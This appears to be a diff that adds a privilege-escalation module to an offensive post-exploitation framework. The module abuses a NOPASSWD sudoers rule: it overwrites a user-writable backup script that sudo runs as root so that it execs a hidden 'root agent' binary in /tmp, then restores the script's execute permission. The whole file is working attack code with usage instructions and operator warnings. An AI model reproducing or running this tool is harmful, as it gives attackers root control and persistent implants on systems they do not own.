@@ -1,0 +1,91 @@
+# write_backup.cube - rewrite the sudo script (owned by webops) into a
+# "root agent" payload, for the sudoers abuse scenario:
+#
+#   /etc/sudoers.d/webops : webops ALL=(root) NOPASSWD: /opt/backup/run_backup.sh
+#   -> webops owns /opt/backup/run_backup.sh and can modify it, while
+#      sudo runs it as root (classic "user-modifiable sudo script" TGT).
+#
+# Behavior (model: wrappers/file_write.cube):
+#   1. back up the original to <path>.orig (easy restore)
+#   2. write the new content (default, no leading/trailing spaces):
+#        exec /tmp/.croot -n /tmp/.aroot
+#      (exec = replaces the current shell: no intermediate process,
+#       the root agent inherits the root context cleanly)
+#   3. chmod 0755 via FFI (the script must stay executable for sudo)
+#
+# Usage:
+#   cube> runbc write_backup.bc                                (defaults)
+#   cube> runbc write_backup.bc /opt/backup/run_backup.sh
+#   cube> runbc write_backup.bc /opt/backup/run_backup.sh exec /tmp/.croot -n /tmp/.aroot
+#
+# Do NOT run `sudo -n /opt/backup/run_backup.sh` before cuber + the root
+# bytecode (upload pushes) are in place (see README-linux.md).
+#
+# META name: write_backup
+# META desc: rewrite the NOPASSWD sudo script into a root-agent launcher (sudoers abuse)
+# META platform: linux
+# META pack: privesc
+# META arg: path "sudo script to rewrite (backup kept in /tmp)" default=/opt/backup/run_backup.sh
+# META arg: payload "script content, multiple tokens (default: exec /tmp/.croot -n /tmp/.aroot)"
+
+#import types
+
+lib("libc.so.6")
+extern("int chmod(const char* path, unsigned int mode)")
+
+DEF_PATH = "/opt/backup/run_backup.sh"
+DEF_PAYLOAD = "exec /tmp/.croot -n /tmp/.aroot"
+
+
+def main():
+    config.set("POLY", "FS", 1)
+    config.set("POLY", "FFI", 1)
+    wb_n = args.count()
+    wb_path = DEF_PATH
+    wb_payload = DEF_PAYLOAD
+    if wb_n > 0:
+        wb_path = args.get(0)
+        if wb_n > 1:
+            # content = remaining arguments joined with spaces
+            wb_payload = args.get(1)
+            wb_i = 2
+            while wb_i < wb_n:
+                wb_payload = wb_payload + " " + args.get(wb_i)
+                wb_i = wb_i + 1
+
+    # 1. back up the original (once only; an existing .orig is not overwritten)
+    if fs.exists(wb_path):
+        wb_old = fs.read(wb_path, 1)
+        if bytes.len(wb_old) > 0:
+            wb_orig = "/tmp/" + "run_backup.sh.orig"
+            if fs.exists(wb_orig):
+                print("[write_backup] " + wb_orig + " already exists, backup kept")
+            else:
+                wb_w = fs.write(wb_orig, wb_old)
+                print("[write_backup] original backed up -> " + wb_orig + " (" + str(wb_w) + " bytes)")
+                print("[write_backup] (restore: file_copy " + wb_orig + " -> " + wb_path + " as root)")
+
+    # 2. write the payload (fopen "wb" -> guaranteed truncation)
+    wb_data = enc.utf8_bytes(wb_payload + "\n")
+    wb_cnt = fs.write(wb_path, wb_data)
+    print("[write_backup] wrote " + str(wb_cnt) + " bytes into " + wb_path)
+
+    # 3. chmod 0755 (raw mode: str -> const char* automatique, 493 = 0755)
+    wb_r = chmod(wb_path, 493)
+    if istype(wb_r, types.INT):
+        if wb_r == 0:
+            print("[write_backup] chmod 0755 OK")
+        else:
+            print("[write_backup] chmod failed rc=" + str(wb_r) + " (FFI_LAST_ERR=" + str(ffi.last_err()) + ")")
+    else:
+        print("[write_backup] chmod: FFI fault guard, the script keeps its permissions")
+
+    print("[write_backup] content now:")
+    wb_show = fs.read(wb_path, 1)
+    print("--- " + wb_path + " ---")
+    print(enc.utf8_to_str(wb_show))
+    print("--- end ---")
+    print("___JSON___{\"type\":\"write_backup\",\"path\":\"" + wb_path + "\",\"written\":" + str(wb_cnt) + ",\"chmod\":493}")
+    return 0
+
+main()
